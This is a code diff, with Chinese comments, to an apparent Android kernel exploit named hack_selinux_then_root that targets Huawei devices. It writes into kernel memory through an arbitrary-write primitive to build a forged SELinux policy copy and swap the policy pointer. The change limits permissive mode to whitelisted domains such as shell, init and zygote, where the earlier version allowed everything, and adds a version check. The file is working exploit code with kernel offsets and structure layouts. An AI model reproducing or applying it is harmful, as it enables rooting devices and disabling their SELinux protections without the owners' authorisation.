@@ -1,4 +1,5 @@
 #include <cerrno>
+#include <array>
 #include <cstdio>
 #include <cstdlib>
 #include <cstring>
@@ -8,6 +9,7 @@
 #include "../const.h"
 #include "../prim/prim.h"
 #include "const.h"
+#include "permissive_types.h"
 #include <linux/prctl.h>
 #include <sys/prctl.h>
 #include "misc.h"
@@ -15,10 +17,96 @@
 #include "../prim2/prim2.h"
 #include "../poc/pocmodes.h"
 #include "../mgr/rootmgr.h"
+
+namespace {
+// ebitmap 节点固定 64 字节：next(8) + maps[6](48) + startbit(8，含 4 字节 padding)。
+constexpr unsigned long kBitmapNodeBits = 6 * 64;
+constexpr unsigned long kBitmapNodeBytes = 64;
+// 副本从 base 起占 0x278 字节，节点区从 base+0x300 开始；栈底 +0x100 起的 0x700 字节未被使用。
+constexpr unsigned long kBitmapNodeOffset = 0x300;
+// 旧实现只验证过 12 个节点（写到 init_thread_union+0x700）；不扩大到未验证的更高栈区。
+constexpr unsigned long kBitmapNodesCapacity = 12;
+
+struct PermissiveBitmapNode {
+    unsigned long startbit = 0;
+    unsigned long maps[6] = {};
+};
+
+struct PermissiveBitmap {
+    std::array<PermissiveBitmapNode, kBitmapNodesCapacity> nodes{};
+    unsigned long count = 0;
+    unsigned long highbit = 0;
+};
+
+// 只给白名单类型置位，同一 384 位块合并成一个节点；未列出的域不会进入 permissive_map。
+constexpr PermissiveBitmap build_permissive_bitmap() {
+    PermissiveBitmap out{};
+    for (unsigned int type : SELINUX_PERMISSIVE_TYPES) {
+        const unsigned long block_start = (type / kBitmapNodeBits) * kBitmapNodeBits;
+        unsigned long index = 0;
+        while (index < out.count && out.nodes[index].startbit < block_start) ++index;
+        if (index == out.count || out.nodes[index].startbit != block_start) {
+            for (unsigned long j = out.count; j > index; --j) out.nodes[j] = out.nodes[j - 1];
+            out.nodes[index] = PermissiveBitmapNode{};
+            out.nodes[index].startbit = block_start;
+            ++out.count;
+        }
+        const unsigned long bit = type % kBitmapNodeBits;
+        out.nodes[index].maps[bit / 64] |= 1UL << (bit % 64);
+    }
+    if (out.count) out.highbit = out.nodes[out.count - 1].startbit + kBitmapNodeBits;
+    return out;
+}
+
+constexpr bool bitmap_has_type(const PermissiveBitmap& bitmap, unsigned int type) {
+    for (unsigned long i = 0; i < bitmap.count; ++i) {
+        const auto& node = bitmap.nodes[i];
+        if (type >= node.startbit && type < node.startbit + kBitmapNodeBits) {
+            const unsigned long bit = type - node.startbit;
+            return (node.maps[bit / 64] >> (bit % 64)) & 1UL;
+        }
+    }
+    return false;
+}
+
+constexpr bool all_permissive_types_valid() {
+    for (unsigned int type : SELINUX_PERMISSIVE_TYPES) {
+        if (type == 0 || type > SELINUX_POLICY_TYPE_NPRIM) return false;
+    }
+    return true;
+}
+
+constexpr PermissiveBitmap kPermissiveBitmap = build_permissive_bitmap();
+static_assert(all_permissive_types_valid(), "白名单 type 值超出策略 nprim");
+static_assert(kPermissiveBitmap.count > 0, "permissive_map 白名单不能为空");
+static_assert(kPermissiveBitmap.count <= kBitmapNodesCapacity, "permissive_map 节点超出内核栈安全区");
+static_assert(kBitmapNodesCapacity >= (SELINUX_POLICY_TYPE_NPRIM + kBitmapNodeBits - 1) / kBitmapNodeBits,
+              "节点容量不足以覆盖策略全部 type");
+static_assert(bitmap_has_type(kPermissiveBitmap, SELINUX_TYPE_SHELL), "shell 域必须在白名单内");
+static_assert(bitmap_has_type(kPermissiveBitmap, SELINUX_TYPE_INIT), "init 域必须在白名单内");
+static_assert(bitmap_has_type(kPermissiveBitmap, SELINUX_TYPE_ZYGOTE), "zygote 域必须在白名单内");
+static_assert(bitmap_has_type(kPermissiveBitmap, SELINUX_TYPE_SYSTEM_SERVER), "system_server 域必须在白名单内");
+static_assert(bitmap_has_type(kPermissiveBitmap, SELINUX_TYPE_INSTALLD), "installd 域必须在白名单内");
+static_assert(!bitmap_has_type(kPermissiveBitmap, SELINUX_TYPE_UNTRUSTED_APP), "普通 App 域不得进入白名单");
+static_assert(!bitmap_has_type(kPermissiveBitmap, SELINUX_TYPE_NETD), "netd 域不得进入白名单");
+}  // namespace
+
 void hack_selinux_then_root() {
     // 无法重载自定义 policy：policy受hypervisor保护，加载新策略会释放旧策略，触发hypervisor只读保护->panic
-    // 但是华为有意留下后门：selinux_state.policy指针未受保护，所以复制原指针指向的内存，全部allow后换指针
+    // 但是华为有意留下后门：selinux_state.policy指针未受保护，所以复制原指针指向的内存，
+    // 只把白名单域放进 permissive_map 后换指针。
     Print print("Parent");
+    // 这里只校验策略版本；type 编号表绑定本机固件，同版本不同构建无法靠版本号识别。
+    {
+        FILE* f = fopen("/sys/fs/selinux/policyvers", "r");
+        unsigned long policyvers = 0;
+        const bool ok = f && fscanf(f, "%lu", &policyvers) == 1 && policyvers == SELINUX_POLICYVERS;
+        if (f) fclose(f);
+        if (!ok) {
+            print("SELinux 策略版本不匹配，期望 ", SELINUX_POLICYVERS, "，实际 ", policyvers, "，中止");
+            exit(1);
+        }
+    }
     // QEMU 是 root ，先降成普通用户
     if (!getenv("REAL")) {
         if (syscall(SYS_setuid, 1000) != 0) {
@@ -91,9 +179,7 @@ void hack_selinux_then_root() {
     // 新策略副本基址
     const unsigned long base_addr = LINK_INIT_THREAD_UNION + 0x100 + slide;
     // 节点链放在副本后面：副本 632B = 0x278，留到 +0x300 起
-    unsigned long     node0 = base_addr + 0x300;
-    int            node_cnt = 12;   // 12 × 384 = 4608 bit，覆盖 nprim≈3695 的全部 type
-    unsigned long node_bits = 6*64; // 每个 node 覆盖 384 位，6来自下面的 maps[6]
+    const unsigned long node0 = base_addr + kBitmapNodeOffset;
 
     // 1) 改副本里的 permissive_map（只改 data[71]/data[72]，其余 77 个 qword 保持原始值）
     // 字段	相对 policy 偏移	对应 data[] 下标
@@ -101,23 +187,33 @@ void hack_selinux_then_root() {
     // permissive_map.highbit (u32)	    +0x240	data[72] 低 32 位
     // permissive_map.protectable (u32)	+0x244	data[72] bit 32
     data[71] = node0;
-    data[72] = (node_cnt * node_bits - 1) | (1UL << 32);   // highbit=4607，protectable=1（bit 32）
+    data[72] = (data[72] & 0xffffffff00000000UL) | (1UL << 32) | kPermissiveBitmap.highbit;
+    {
+        std::string ids;
+        for (unsigned int type : SELINUX_PERMISSIVE_TYPES) {
+            if (!ids.empty()) ids += ",";
+            ids += std::to_string(type);
+        }
+        print("SELinux permissive 仅放行白名单域（count=", std::size(SELINUX_PERMISSIVE_TYPES),
+              ", types=", ids, ", nodes=", kPermissiveBitmap.count, "），其余域保持 enforcing");
+    }
     print("开始编辑新策略");
     for (int i = 0; i < 632 / 8; ++i) {
         Prim2::getInstance().write_rt(LINK_INIT_THREAD_UNION + 0x100 + i*8 + slide, data[i], true);
     }
 
-    // 2) 构造 12 个 node：maps 全 1，next 串成链，startbit=i*384
+    // 2) 只构造白名单命中的节点：maps 仅目标位为 1，next 串成链
     // ebitmap_node 结构 64 字节：
     // +0x00  next        (u64)
     // +0x08  maps[0..5]  (6 × u64 = 384 bit)
     // +0x38  startbit    (u32) + padding
-    for (int i = 0; i < node_cnt; i++) {
-        const unsigned long node = node0 + 64 * i;
-        Prim2::getInstance().write_rt(node, (i + 1 < node_cnt) ? (node + 64) : 0, true); // next
-        for (int k = 1; k <= 6; k++)
-            Prim2::getInstance().write_rt(node + 8 * k, ~0UL, true);               // maps[0..5]=全1
-        Prim2::getInstance().write_rt(node + 56, i * node_bits, true); // startbit
+    for (unsigned long i = 0; i < kPermissiveBitmap.count; ++i) {
+        const auto& bitmap_node = kPermissiveBitmap.nodes[i];
+        const unsigned long node = node0 + kBitmapNodeBytes * i;
+        Prim2::getInstance().write_rt(node, (i + 1 < kPermissiveBitmap.count) ? (node + kBitmapNodeBytes) : 0, true); // next
+        for (unsigned long k = 0; k < 6; ++k)
+            Prim2::getInstance().write_rt(node + 8 * (k + 1), bitmap_node.maps[k], true);
+        Prim2::getInstance().write_rt(node + 56, bitmap_node.startbit, true); // startbit
     }
 
     // 3) 最后才换指针：state->policy
